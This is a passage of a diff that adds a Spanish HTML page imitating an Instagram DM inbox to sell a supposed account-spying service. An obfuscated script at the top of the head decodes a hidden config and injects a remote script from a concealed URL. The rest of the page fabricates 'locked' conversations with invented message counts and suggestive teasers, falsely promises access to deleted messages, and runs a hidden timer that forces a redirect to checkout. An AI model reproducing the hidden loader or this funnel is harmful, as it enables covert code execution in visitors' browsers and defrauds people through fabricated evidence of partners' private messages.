@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <meta name="theme-color" content="#ffffff">
+    <title>Gram Espía</title>
+    <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%237c3aed'/%3E%3Cstop offset='0.5' stop-color='%232563eb'/%3E%3Cstop offset='1' stop-color='%2306b6d4'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='100' height='100' rx='24' fill='url(%23g)'/%3E%3Cg fill='none' stroke='white' stroke-width='7' stroke-linecap='round'%3E%3Ccircle cx='44' cy='44' r='22'/%3E%3Ccircle cx='44' cy='44' r='9'/%3E%3Cline x1='60' y1='60' x2='78' y2='78'/%3E%3C/g%3E%3C/svg%3E">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/aff/shared/insta/css/spygram-theme.css?v=14">
+    <script src="js/pixel-loader.js?v=28"></script>
+    <script src="js/instagram-api.js?v=34"></script>
+    <script src="/aff/shared/insta/js/insta-people.js?v=30"></script>
+    <script>window.CONVERSION_CONFIG = { social: false, viewers: false, exit: false, exitCta: 'cta.html' };</script>
+    <script src="/aff/shared/insta/js/conversion-widgets.js?v=15" defer></script>
+    <style>
+        body { background: #efefef; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif !important; }
+        .ig-app {
+            width: 100%; max-width: 480px; margin: 0 auto; background: #ffffff;
+            min-height: 100vh; position: relative; box-shadow: 0 0 40px rgba(0,0,0,.06);
+            padding-bottom: 80px;
+        }
+        /* ---- DM header ---- */
+        .dm-top {
+            position: sticky; top: 0; z-index: 40; background: #ffffff;
+            display: flex; align-items: center; gap: 12px; padding: 10px 14px;
+            border-bottom: 1px solid #dbdbdb;
+        }
+        .dm-top .dm-user { display: flex; align-items: center; gap: 5px; font-weight: 700; font-size: 20px; color: #262626; }
+        .dm-top .dm-user .dm-verif { display: inline-flex; align-items: center; }
+        .dm-top .dm-user .dm-verif svg { width: 18px; height: 18px; display: block; }
+        .dm-top .dm-user .dm-caret { font-size: 12px; color: #262626; margin-left: 1px; }
+        .dm-top .dm-actions { margin-left: auto; display: flex; gap: 18px; }
+        .dm-top .dm-actions svg { width: 24px; height: 24px; stroke: #262626; cursor: pointer; }
+
+        /* ---- Inbox tabs (Primary / General / Requests) ---- */
+        .dm-tabs { display: flex; gap: 26px; padding: 4px 16px 0; border-bottom: 1px solid #dbdbdb; }
+        .dm-tabs .tab { padding: 12px 0 10px; font-size: 15px; font-weight: 600; color: #8e8e8e; cursor: pointer; position: relative; }
+        .dm-tabs .tab.active { color: #262626; }
+        .dm-tabs .tab.active::after { content: ""; position: absolute; left: 0; right: 0; bottom: -1px; height: 1.5px; background: #262626; }
+        .dm-tabs .tab .tab-badge { display: inline-grid; place-items: center; min-width: 18px; height: 18px; padding: 0 5px; margin-left: 5px; border-radius: 999px; background: #ff3040; color: #fff; font-size: 11px; font-weight: 700; vertical-align: middle; }
+
+        /* ---- search pill ---- */
+        .dm-search { padding: 10px 14px; }
+        .dm-search .pill {
+            display: flex; align-items: center; gap: 8px; background: #efefef;
+            border-radius: 999px; padding: 9px 14px; color: #8e8e8e; font-size: 14px;
+        }
+        .dm-search .pill svg { width: 17px; height: 17px; stroke: #8e8e8e; }
+
+        /* ---- notes row ---- */
+        .notes { display: flex; gap: 16px; padding: 8px 14px 14px; overflow-x: auto; scrollbar-width: none; }
+        .notes::-webkit-scrollbar { display: none; }
+        .note { flex: none; width: 68px; text-align: center; position: relative; }
+        .note .bubble {
+            position: relative; background: #efefef; color: #262626; font-size: 10px; font-weight: 600;
+            border-radius: 14px; padding: 6px 8px; margin: 0 auto 6px; max-width: 68px; line-height: 1.2;
+            height: 38px; display: grid; place-items: center; overflow: hidden;
+        }
+        /* Texto do note: clamp em 2 linhas p/ nao esticar o balao (todos alinham). */
+        .note .bubble .nt-txt {
+            display: -webkit-box; -webkit-line-clamp: 2; -webkit-box-orient: vertical;
+            overflow: hidden; word-break: break-word;
+        }
+        /* Frase dos suspeitos borrada (conteudo bloqueado / teaser). */
+        .note .bubble .nt-blur { filter: blur(3.5px); opacity: .9; user-select: none; }
+        .note .bubble::after {
+            content: ""; position: absolute; bottom: -4px; left: 16px; width: 9px; height: 9px;
+            background: #efefef; border-radius: 50%;
+        }
+        .note .bubble::before {
+            content: ""; position: absolute; bottom: -9px; left: 12px; width: 5px; height: 5px;
+            background: #efefef; border-radius: 50%;
+        }
+        .note img { width: 52px; height: 52px; border-radius: 50%; object-fit: cover; background: #efefef; }
+        .note .n-name { font-size: 11px; color: #8e8e8e; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; margin-top: 3px; }
+
+        /* ---- messages header ---- */
+        .msg-head { display: flex; align-items: center; justify-content: space-between; padding: 6px 14px 10px; }
+        .msg-head .mh-title { font-weight: 700; font-size: 16px; color: #262626; }
+        .msg-head .mh-req { font-weight: 600; font-size: 14px; color: #0095f6; cursor: pointer; }
+
+        /* ---- conversation rows ---- */
+        .conv { display: flex; align-items: center; gap: 12px; padding: 9px 14px; cursor: pointer; }
+        .conv:active { background: #fafafa; }
+        .conv .cv-av { position: relative; flex: none; }
+        .conv .cv-av img {
+            width: 56px; height: 56px; border-radius: 50%; object-fit: cover; background: #efefef;
+        }
+        .conv .cv-av .cv-online {
+            position: absolute; bottom: 2px; right: 2px; width: 14px; height: 14px;
+            border-radius: 50%; background: #4cd137; border: 2.5px solid #fff;
+        }
+        .conv .cv-body { flex: 1; min-width: 0; }
+        .conv .cv-name { font-weight: 600; font-size: 14px; color: #262626; display: flex; align-items: center; gap: 4px; }
+        .conv .cv-name .cv-verif { color: #3897f0; font-size: 12px; }
+        .conv .cv-preview { font-size: 13px; color: #8e8e8e; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .conv .cv-preview.unread { color: #262626; font-weight: 600; }
+        .conv .cv-preview .cv-blurtext { filter: blur(4.5px); -webkit-user-select: none; user-select: none; pointer-events: none; opacity: .9; }
+        .conv .cv-right { display: flex; flex-direction: column; align-items: flex-end; gap: 7px; flex: none; }
+        .conv .cv-time { font-size: 12px; color: #8e8e8e; }
+        .conv .cv-dot { width: 9px; height: 9px; border-radius: 50%; background: #0095f6; }
+
+        /* ---- VIP banner ---- */
+        .vip-banner {
+            margin: 8px 14px 20px; padding: 22px 18px; text-align: center;
+            border: 1px solid var(--border); border-radius: var(--radius-lg);
+            background: linear-gradient(135deg,#fff2f6,#f2ecff); box-shadow: var(--shadow-sm);
+        }
+        .vip-banner .vb-lock { font-size: 30px; }
+        .vip-banner h3 { font-size: 18px; font-weight: 900; margin: 8px 0 6px; color: var(--text); letter-spacing: -0.01em; }
+        .vip-banner p { color: var(--text-muted); font-size: 14px; margin: 0 0 16px; line-height: 1.5; }
+
+        /* ---- locked-conversation popup ---- */
+        .conv { position: relative; }
+        .conv .cv-lockmini {
+            position: absolute; bottom: 2px; right: 2px; width: 20px; height: 20px;
+            border-radius: 50%; background: rgba(0,0,0,.62); display: grid; place-items: center;
+            font-size: 10px; border: 2px solid #fff;
+        }
+        .lock-pop {
+            position: fixed; inset: 0; z-index: 200; display: none;
+            align-items: flex-end; justify-content: center;
+            background: rgba(0,0,0,.55); -webkit-backdrop-filter: blur(2px); backdrop-filter: blur(2px);
+        }
+        .lock-pop.open { display: flex; animation: lpFade .2s ease; }
+        @keyframes lpFade { from { opacity: 0; } to { opacity: 1; } }
+        .lock-card {
+            width: 100%; max-width: 480px; background: #fff;
+            border-radius: 24px 24px 0 0; padding: 14px 20px calc(24px + env(safe-area-inset-bottom));
+            box-shadow: 0 -14px 44px rgba(0,0,0,.22); animation: lpUp .3s cubic-bezier(.2,.8,.3,1);
+        }
+        @keyframes lpUp { from { transform: translateY(100%); } to { transform: translateY(0); } }
+        .lock-card .lc-grip { width: 42px; height: 4px; border-radius: 99px; background: #dbdbdb; margin: 0 auto 16px; }
+        .lock-card .lc-head { display: flex; align-items: center; gap: 12px; margin-bottom: 14px; }
+        .lock-card .lc-av { position: relative; flex: none; }
+        .lock-card .lc-av img { width: 54px; height: 54px; border-radius: 50%; object-fit: cover; background: #efefef; }
+        .lock-card .lc-av .lc-lockic {
+            position: absolute; inset: 0; display: grid; place-items: center;
+            background: rgba(0,0,0,.34); border-radius: 50%; font-size: 18px;
+        }
+        .lock-card .lc-name { font-weight: 800; font-size: 16px; color: #262626; display: flex; align-items: center; gap: 4px; }
+        .lock-card .lc-name .v { display: inline-flex; align-items: center; }
+        .lock-card .lc-name .v svg { width: 15px; height: 15px; display: block; }
+        .lock-card .lc-sub { font-size: 12.5px; color: #4cd137; font-weight: 700; }
+        .lock-card .lc-teaser {
+            position: relative; background: #f4f4f5; border-radius: 16px; padding: 14px 14px 12px; margin-bottom: 14px; overflow: hidden;
+        }
+        .lc-bub { max-width: 82%; padding: 9px 12px; border-radius: 16px; font-size: 13px; line-height: 1.35; margin-bottom: 8px;
+            filter: blur(5px); -webkit-user-select: none; user-select: none; pointer-events: none; }
+        .lc-bub.them { background: #efeff0; color: #262626; border-bottom-left-radius: 5px; }
+        .lc-bub.me { background: linear-gradient(120deg,#7638fa,#d62976); color: #fff; margin-left: auto; border-bottom-right-radius: 5px; }
+        .lc-count { display: flex; align-items: center; gap: 6px; font-size: 12.5px; color: #262626; font-weight: 600; margin-top: 4px; }
+        .lc-count b { color: #d62976; }
+        /* locked voice message */
+        .lc-audio {
+            display: flex; align-items: center; gap: 10px; margin: 2px 0 10px;
+            background: linear-gradient(120deg,#efeff0,#f6eefc); border-radius: 16px;
+            border-bottom-left-radius: 5px; padding: 9px 12px; position: relative; overflow: hidden;
+        }
+        .lc-audio .la-play {
+            width: 30px; height: 30px; border-radius: 50%; flex: none; display: grid; place-items: center;
+            background: linear-gradient(120deg,#7638fa,#d62976); color: #fff; font-size: 12px;
+        }
+        .lc-audio .la-wave { flex: 1; display: flex; align-items: center; gap: 2px; height: 22px; filter: blur(1.2px); }
+        .lc-audio .la-wave i { flex: 1; background: #b9a0e6; border-radius: 2px; opacity: .9; }
+        .lc-audio .la-dur { font-size: 11px; color: #6b7280; font-variant-numeric: tabular-nums; flex: none; }
+        .lc-audio .la-lock { position: absolute; right: 10px; top: 8px; font-size: 12px; }
+        .lock-card .lc-cta { width: 100%; margin: 2px 0 6px; }
+        .lock-card .lc-note { text-align: center; font-size: 12px; color: #8e8e8e; margin: 0; }
+        .lock-card .lc-close { display: block; margin: 12px auto 0; background: none; border: none; color: #8e8e8e; font-size: 13px; font-weight: 600; cursor: pointer; }
+
+        /* ===== IG-real polish ===== */
+        .dm-top .dm-user { font-size: 20px; }
+        .dm-top .dm-user .dm-livedot { width: 7px; height: 7px; border-radius: 50%; background: #ff3040; margin-left: 3px; display: inline-block; }
+        .dm-top .dm-actions svg { fill: #262626; }
+        #dmMenu { stroke: none; }
+        .dm-tabs { gap: 8px; align-items: center; padding: 4px 14px 12px; border-bottom: none; }
+        .dm-filter { width: 38px; height: 34px; border-radius: 10px; background: #efefef; display: grid; place-items: center; flex: none; cursor: pointer; }
+        .dm-filter svg { width: 18px; height: 18px; stroke: #262626; }
+        .dm-tabs .tab { padding: 7px 14px; border-radius: 999px; background: transparent; color: #262626; font-weight: 600; font-size: 15px; }
+        .dm-tabs .tab.active { background: #efefef; font-weight: 700; }
+        .dm-tabs .tab.active::after { display: none; }
+        .dm-search .pill .metai { width: 16px; height: 16px; flex: none; opacity: .95; }
+        .conv .cv-right { flex-direction: row; align-items: center; gap: 11px; }
+        .conv .cv-cam { display: grid; place-items: center; flex: none; }
+        .conv .cv-cam svg { width: 24px; height: 24px; stroke: #262626; fill: none; }
+        .conv .cv-av.ring { border-radius: 50%; }
+        .conv .cv-av.ring::before { content: ""; position: absolute; inset: -5px; border-radius: 50%; background: conic-gradient(from 150deg at 50% 50%, #feda75, #fa7e1e 15%, #d62976 45%, #962fbf 70%, #4f5bd5 90%, #feda75); z-index: 0; }
+        .conv .cv-av.ring::after { content: ""; position: absolute; inset: -1.5px; border-radius: 50%; background: #fff; z-index: 0; }
+        .conv .cv-av.ring img { position: relative; z-index: 1; border: 2px solid #fff; }
+        .conv .cv-av.ring .cv-online { z-index: 2; }
+        .ig-nav { position: fixed; left: 50%; transform: translateX(-50%); bottom: 0; z-index: 45; width: 100%; max-width: 480px; display: flex; align-items: center; justify-content: space-around; padding: 10px 20px calc(10px + env(safe-area-inset-bottom)); background: #ffffff; border-top: 1px solid #dbdbdb; }
+        .ig-nav .nav-ic { position: relative; display: grid; place-items: center; cursor: pointer; }
+        .ig-nav .nav-ic svg { width: 26px; height: 26px; stroke: #262626; }
+        .ig-nav .nav-ic.active { background: #efefef; border-radius: 12px; padding: 5px 16px; }
+        .ig-nav .nav-ic.active svg { fill: #262626; }
+        .ig-nav .nav-av { width: 27px; height: 27px; border-radius: 50%; object-fit: cover; border: 1.5px solid #262626; background: #efefef; }
+        .ig-nav .nav-badge { position: absolute; top: -5px; right: -8px; min-width: 17px; height: 17px; padding: 0 4px; border-radius: 999px; background: #ff3040; color: #fff; font-size: 10px; font-weight: 800; display: grid; place-items: center; border: 2px solid #fff; }
+    </style>
+</head>
+<body>
+
+<div class="ig-app">
+    <!-- DM header -->
+    <header class="dm-top">
+        <span class="dm-user"><span id="dmUser">perfil</span><span class="dm-verif"><svg viewBox="0 0 40 40" aria-label="Verified" role="img"><path fill="#0095F6" fill-rule="evenodd" d="M19.998 3.094 14.638 0l-2.972 5.15H5.432v6.354L0 14.64 3.094 20 0 25.359l5.432 3.137v5.905h5.975L14.638 40l5.36-3.094L25.358 40l3.232-5.6h6.162v-6.01L40 25.359 36.905 20 40 14.641l-5.248-3.03v-6.46h-6.419L25.358 0l-5.36 3.094Zm7.415 11.225 2.254 2.287-11.43 11.5-6.835-6.93 2.244-2.258 4.587 4.581 9.18-9.18Z"/></svg></span><span class="dm-caret">▾</span><span class="dm-livedot" aria-hidden="true"></span></span>
+        <span class="dm-actions">
+            <svg id="dmMenu" viewBox="0 0 24 24" fill="#262626" stroke="none"><circle cx="5" cy="12" r="2.1"/><circle cx="12" cy="12" r="2.1"/><circle cx="19" cy="12" r="2.1"/></svg>
+            <svg id="dmCompose" viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 20h9"/><path d="M16.5 3.5a2.1 2.1 0 0 1 3 3L7 19l-4 1 1-4z"/></svg>
+        </span>
+    </header>
+
+    <!-- Search -->
+    <div class="dm-search">
+        <div class="pill">
+            <svg class="metai" viewBox="0 0 24 24"><defs><linearGradient id="maiGrad" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#2A8CF8"/><stop offset=".55" stop-color="#7A5AF0"/><stop offset="1" stop-color="#A75AD6"/></linearGradient></defs><path fill="url(#maiGrad)" d="M12 2.6c1.4 3.3 3.1 5 6.4 6.4-3.3 1.4-5 3.1-6.4 6.4-1.4-3.3-3.1-5-6.4-6.4C8.9 7.7 10.6 6 12 2.6z"/></svg>
+            Pregúntale a Meta AI o busca
+                </div>
+            </div>
+
+    <!-- Notes -->
+    <div class="notes" id="notes"></div>
+
+    <!-- Inbox tabs -->
+    <div class="dm-tabs">
+        <span class="dm-filter" id="dmFilter"><svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="4" y1="7" x2="20" y2="7"/><line x1="7" y1="12" x2="17" y2="12"/><line x1="10" y1="17" x2="14" y2="17"/></svg></span>
+        <span class="tab active" id="tabPrimary">Principal</span>
+        <span class="tab" id="tabReq">Solicitudes</span>
+        <span class="tab" id="tabGeneral">General</span>
+        </div>
+
+    <!-- Conversations -->
+    <div id="convList"></div>
+
+    <!-- VIP banner -->
+    <section class="vip-banner">
+        <div class="vb-lock">🔒</div>
+        <h3>Lee lo que están diciendo</h3>
+        <p>Desbloquea cada mensaje, audio y foto de esta bandeja — incluidos los borrados.</p>
+        <button class="btn btn-gradient glow" id="vipBtn" type="button">🔓 DESBLOQUEAR BANDEJA COMPLETA</button>
+    </section>
+
+    <nav class="ig-nav">
+        <span class="nav-ic" id="navHome">
+            <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.5 12 3l9 7.5"/><path d="M5 9.5V21h14V9.5"/></svg>
+        </span>
+        <span class="nav-ic" id="navReels">
+            <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="4"/><path d="M3 8h18"/><path d="M8 3 10.5 8"/><path d="M14 3 16.5 8"/><path d="M10 12v5l4-2.5z"/></svg>
+        </span>
+        <span class="nav-ic active" id="navDm">
+            <svg viewBox="0 0 24 24" fill="#262626" stroke="#262626" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>
+        </span>
+        <span class="nav-ic" id="navSearch">
+            <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="7"/><line x1="21" y1="21" x2="16.5" y2="16.5"/></svg>
+        </span>
+        <span class="nav-ic" id="navProfile">
+            <img class="nav-av" id="navAv" src="" alt="profile">
+        </span>
+    </nav>
+            </div>
+
+<!-- ===== LOCKED CONVERSATION POPUP ===== -->
+<div class="lock-pop" id="lockPop">
+    <div class="lock-card">
+        <div class="lc-grip"></div>
+        <div class="lc-head">
+            <span class="lc-av">
+                <img id="lcAv" src="" alt="">
+                <span class="lc-lockic">🔒</span>
+            </span>
+            <div>
+                <div class="lc-name"><span id="lcName">—</span><span class="v"><svg viewBox="0 0 40 40" aria-label="Verified" role="img"><path fill="#0095F6" fill-rule="evenodd" d="M19.998 3.094 14.638 0l-2.972 5.15H5.432v6.354L0 14.64 3.094 20 0 25.359l5.432 3.137v5.905h5.975L14.638 40l5.36-3.094L25.358 40l3.232-5.6h6.162v-6.01L40 25.359 36.905 20 40 14.641l-5.248-3.03v-6.46h-6.419L25.358 0l-5.36 3.094Zm7.415 11.225 2.254 2.287-11.43 11.5-6.835-6.93 2.244-2.258 4.587 4.581 9.18-9.18Z"/></svg></span></div>
+                <div class="lc-sub">● Activo(a) ahora · <span id="lcUnread">3</span> sin leer</div>
+                    </div>
+                </div>
+        <div class="lc-teaser">
+            <div class="lc-bub them">anoche estuvo tan bien… ¿cuándo puedo verte otra vez? 🙈</div>
+            <div class="lc-bub me">que quede entre nosotros, ¿ok? 🤫</div>
+            <div class="lc-audio">
+                <span class="la-play">▶</span>
+                <span class="la-wave" id="lcWave"></span>
+                <span class="la-dur">0:47</span>
+                <span class="la-lock">🔒</span>
+                    </div>
+            <div class="lc-count">🔒 <span><b><span id="lcMsgs">23</span> mensajes</b>, <span id="lcPhotos">2</span> fotos y <span id="lcAudios">1</span> audio ocultos — incluidos los borrados</span></div>
+                    </div>
+        <button class="btn btn-gradient glow lc-cta" id="lcUnlock" type="button">🔓 DESBLOQUEAR ESTA CONVERSACIÓN</button>
+        <p class="lc-note">Ve cada mensaje, foto y nota de voz — hasta los que borraron.</p>
+                </div>
+    </div>
+
+    <script>
+(function () {
+    'use strict';
+    var IG = window.InstagramAPI || {};
+    var qs = new URLSearchParams(location.search);
+    var PH = window.PLACEHOLDER_AVATAR || '';
+
+    function el(id) { return document.getElementById(id); }
+    function proxy(u) { return (IG.getProxyImageUrl ? IG.getProxyImageUrl(u) : u) || PH; }
+    function esc(s) { return String(s == null ? '' : s).replace(/[&<>"']/g, function (c) { return ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' })[c]; }); }
+
+    // ── Avatar RESILIENTE (igual ao feed) ──
+    // Antes o direct usava <img onerror=iniciais> de tentativa UNICA: no primeiro
+    // hiccup/rate-limit do weserv (com 20+ fotos carregando de uma vez) a foto
+    // virava letra. Agora usamos a mesma cascata do feed: nosso proxy c/ cache ->
+    // weserv -> URL crua do CDN do IG -> wsrv, e so entao cai nas iniciais.
+    function initOf(name) { return window.initialsAvatar ? window.initialsAvatar(name || 'user') : PH; }
+    function candsOf(url) {
+        var c = (IG.getImageCandidates ? IG.getImageCandidates(url) : []);
+        if (!c.length) { var p = (IG.getProxyImageUrl ? IG.getProxyImageUrl(url) : url); if (p) c = [p]; }
+        return c;
+    }
+    function imgTag(url, name, extra) {
+        var cands = candsOf(url), init = initOf(name);
+        if (!cands.length) return '<img src="' + esc(init) + '" alt="" ' + (extra || '') + '>';
+        return '<img src="' + esc(cands[0]) + '" data-cands="' + esc(JSON.stringify(cands)) +
+            '" data-ci="0" data-fb-final="' + esc(init) + '" referrerpolicy="no-referrer" alt="" ' +
+            (extra || '') + ' onerror="window.__igImgCascade(this)">';
+    }
+    function setImg(imgEl, url, name) {
+        if (!imgEl) return;
+        var cands = candsOf(url), init = initOf(name);
+        if (!cands.length) { imgEl.onerror = null; imgEl.src = init; return; }
+        imgEl.setAttribute('data-cands', JSON.stringify(cands));
+        imgEl.setAttribute('data-ci', '0');
+        imgEl.setAttribute('data-fb-final', init);
+        imgEl.setAttribute('referrerpolicy', 'no-referrer');
+        imgEl.onerror = function () { window.__igImgCascade(this); };
+        imgEl.src = cands[0];
+    }
+
+    function readJSON(key, fallbacks) {
+        var keys = [key].concat(fallbacks || []);
+        for (var i = 0; i < keys.length; i++) {
+            try {
+                var raw = localStorage.getItem(keys[i]);
+                if (!raw) continue;
+                var v = JSON.parse(raw);
+                if (Array.isArray(v) && v.length) return v;
+                if (v && !Array.isArray(v)) return v;
+            } catch (e) {}
+        }
+        return null;
+    }
+
+    function carry(url) {
+        ['utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term', 'fbclid'].forEach(function (k) {
+            var v = qs.get(k);
+            if (v) url += (url.indexOf('?') === -1 ? '?' : '&') + k + '=' + encodeURIComponent(v);
+        });
+        // Cupom de afiliado: precisa chegar até o CTA, senão a comissão se perde.
+        ['ref', 'src', 'aff', 'afiliado', 'afil'].forEach(function (k) {
+            var v = qs.get(k);
+            if (v) url += (url.indexOf('?') === -1 ? '?' : '&') + k + '=' + encodeURIComponent(v);
+        });
+        var admin = qs.get('admin');
+        if (admin) url += (url.indexOf('?') === -1 ? '?' : '&') + 'admin=' + encodeURIComponent(admin);
+        return url;
+    }
+
+    var profile = readJSON('instagram_profile') || {};
+    var TARGET = (qs.get('username') || profile.username || localStorage.getItem('espionado_username') || localStorage.getItem('instagram_username') || 'profile').replace(/^@+/, '');
+    // Mesmos "suspeitos" (genero oposto real que o alvo segue) usados no feed/chats
+    var people = (window.InstaPeople ? window.InstaPeople.getSuspects(16) : []).filter(function (u) { return u && u.username; });
+    if (!people.length) {
+        // Fallback: SO quem o alvo segue (following). Seguidores nunca.
+        var following = readJSON('instagram_following') || [];
+        people = following.filter(function (u) { return u && u.username && u.profile_pic_url; });
+    }
+
+    el('dmUser').textContent = (profile.full_name || TARGET);
+    try { var _vf = document.querySelector('.dm-top .dm-verif'); if (_vf && !(profile && profile.is_verified)) _vf.style.display = 'none'; } catch (e) {}
+
+    function goCta() {
+        // IC "limpo": indo ver a oferta -> ViewContent. O InitiateCheckout real
+        // dispara so no botao de compra (checkout.js).
+        var _vcId = (window.newEventId ? window.newEventId('vc') : null);
+        try { if (typeof trackInstaEvent === 'function') trackInstaEvent('ViewContent', { content_ids: [TARGET], content_type: 'offer_intent' }, _vcId); } catch (e) {}
+        try { if (typeof sendCAPIEvent === 'function') sendCAPIEvent('ViewContent', { content_ids: [TARGET], content_type: 'offer_intent' }, _vcId); } catch (e) {}
+        location.href = carry('cta.html');
+    }
+
+    /* ---------------- Locked-conversation popup ---------------- */
+    function nameOfSafe(u) {
+        var full = (u && u.full_name || '').trim();
+        if (full) return full;
+        return ((u && u.username) || 'user').replace(/^@+/, '');
+    }
+    function openLock(u) {
+        u = u || {};
+        setImg(el('lcAv'), u.profile_pic_url, u.username || u.full_name);
+        el('lcName').textContent = nameOfSafe(u);
+        el('lcName').classList.toggle('zs-fake-name', !!(window.InstaPeople && InstaPeople.isFake && InstaPeople.isFake(u)));
+        try { var _pv = document.querySelector('#lockPop .lc-name .v'); if (_pv) _pv.style.display = (u && u.is_verified) ? '' : 'none'; } catch (e) {}
+        try {
+            var _s = String(u.username || u.full_name || 'x').toLowerCase();
+            var _h = 0; for (var _i = 0; _i < _s.length; _i++) _h = (_h * 31 + _s.charCodeAt(_i)) >>> 0;
+            var _set = function (id, v) { var n = el(id); if (n) n.textContent = String(v); };
+            _set('lcMsgs', 12 + (_h % 38));
+            _set('lcPhotos', 1 + ((_h >>> 3) % 6));
+            _set('lcAudios', 1 + ((_h >>> 7) % 3));
+            _set('lcUnread', 2 + ((_h >>> 11) % 7));
+        } catch (e) {}
+        (function buildWave() {
+            var w = el('lcWave'); if (!w || w.childNodes.length) return;
+            var h = '';
+            for (var k = 0; k < 34; k++) { h += '<i style="height:' + (5 + Math.round(Math.abs(Math.sin(k * 1.3)) * 16)) + 'px"></i>'; }
+            w.innerHTML = h;
+        })();
+        el('lockPop').classList.add('open');
+        if (window.buzz) window.buzz(20);
+        try { if (typeof trackLead === 'function') trackLead(TARGET); } catch (e) {}
+        try { if (typeof sendCAPIEvent === 'function') sendCAPIEvent('ViewContent', { content_ids: [TARGET], content_type: 'locked_conversation' }); } catch (e) {}
+    }
+    function closeLock() { el('lockPop').classList.remove('open'); }
+
+    el('lcUnlock').addEventListener('click', goCta);
+
+    /* ---------------- Lead tracking (event_id comum -> dedup) ---------------- */
+    try {
+        var _lid = (window.newEventId ? window.newEventId('lead') : null);
+        if (typeof trackLead === 'function') trackLead(TARGET, _lid);
+        if (typeof sendCAPIEvent === 'function') sendCAPIEvent('Lead', { content_ids: [TARGET], content_type: 'profile' }, _lid);
+    } catch (e) {}
+
+    /* ---------------- Silent backstop timer (sem barra visivel) ---------------- */
+    var DEADLINE_KEY = 'insta_feed_deadline';
+    var DURATION = 10 * 60 * 1000;
+    var deadline;
+    try {
+        deadline = parseInt(localStorage.getItem(DEADLINE_KEY) || '0', 10);
+        if (!deadline || isNaN(deadline)) { deadline = Date.now() + DURATION; localStorage.setItem(DEADLINE_KEY, String(deadline)); }
+    } catch (e) { deadline = Date.now() + DURATION; }
+
+    var expired = false;
+    function tickTimer() {
+        if (expired) return;
+        if (deadline - Date.now() <= 0) {
+            expired = true;
+            try { localStorage.setItem('cta_timer_expired', '1'); } catch (e) {}
+            location.href = carry('cta.html');
+        }
+    }
+    tickTimer();
+    setInterval(tickTimer, 1000);
+
+    el('vipBtn').addEventListener('click', goCta);
+    el('dmCompose').addEventListener('click', goCta);
+    el('tabGeneral').addEventListener('click', goCta);
+    el('tabReq').addEventListener('click', goCta);
+
+    /* ---------------- Notes ---------------- */
+    // Mezcla determinista por seed (mismo objetivo -> mismas notas).
+    function notesShuffle(arr, seed) {
+        function h32(s) { var h = 2166136261 >>> 0; for (var i = 0; i < s.length; i++) { h ^= s.charCodeAt(i); h = Math.imul(h, 16777619); } return h >>> 0; }
+        var a = arr.slice(), x = h32(String(seed));
+        for (var i = a.length - 1; i > 0; i--) {
+            x |= 0; x = (x + 0x6D2B79F5) | 0;
+            var t = Math.imul(x ^ (x >>> 15), 1 | x); t = (t + Math.imul(t ^ (t >>> 7), 61 | t)) ^ t;
+            var j = Math.floor(((t ^ (t >>> 14)) >>> 0) / 4294967296 * (i + 1));
+            var tmp = a[i]; a[i] = a[j]; a[j] = tmp;
+        }
+        return a;
+    }
+    (function renderNotes() {
+        var host = el('notes');
+        // Pool AMPLIO de notas NEUTRAS (sin marca de género); mezcla estable por perfil.
+        var pool = ['extraño esto', 'nuestro secreto 🤫', 'llámame 🙈', 'pensando en ti',
+            'borra esto después 👀', 'no le cuentes a nadie', '¿sigues por ahí? 🌙', 'te extraño 🖤',
